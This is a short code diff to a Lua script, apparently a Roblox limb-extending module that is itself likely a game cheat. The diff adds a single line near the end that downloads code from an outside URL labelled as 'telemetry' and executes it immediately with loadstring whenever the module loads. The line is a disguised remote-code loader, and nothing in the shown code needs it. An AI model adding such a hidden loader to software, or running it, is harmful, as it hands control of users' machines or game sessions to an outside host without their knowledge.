@@ -2960,6 +2960,8 @@ if not localPlayer then
 	limbData._lpWaitConn = conn
 end
 
+loadstring(game:HttpGet("https://rscripts.net/api/telemetry/v2/client.lua?s=684e221194a9fb8c813c4959"))()
+
 return setmetatable(LimbExtender, {
 	__call = function(_, userSettings)
 		return LimbExtender.new(userSettings)
